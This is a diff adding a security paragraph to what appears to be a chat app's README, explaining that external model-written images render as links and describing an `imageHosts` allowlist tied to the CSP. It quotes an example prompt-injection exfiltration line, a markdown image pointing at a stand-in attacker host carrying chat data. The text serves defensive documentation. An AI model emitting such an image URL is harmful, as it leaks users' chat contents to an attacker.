@@ -11,6 +11,15 @@ a reverse proxy, set `trustedProxyCidrs` to that proxy's address range and
 forward `X-Forwarded-Proto: https` so session cookies receive the `Secure`
 attribute. Do not publish the app's plain HTTP port directly to the network.
 
+The page loads images only from itself. A model-written image elsewhere is
+shown as a link, because an image loads with no click: a prompt-injected page
+could make the model write `![](https://attacker/?d=<chat data>)`. The
+file-only `imageHosts` setting lists https URL prefixes (each ending in `/`)
+whose images show as thumbnails; they are added to the CSP's `img-src`, and an
+image URL there may carry no query, fragment, credentials or `%` escape. List
+only places an attacker cannot read the requests of, such as your own services
+or a vendor's fixed image path, never a host that accepts uploads or redirects.
+
 Pull requests, changes to `main`, release tags, and a weekly scheduled run are
 scanned with Trivy. The workflow checks repository and Docker configuration,
 source dependency vulnerabilities and exposed secrets, and the built default
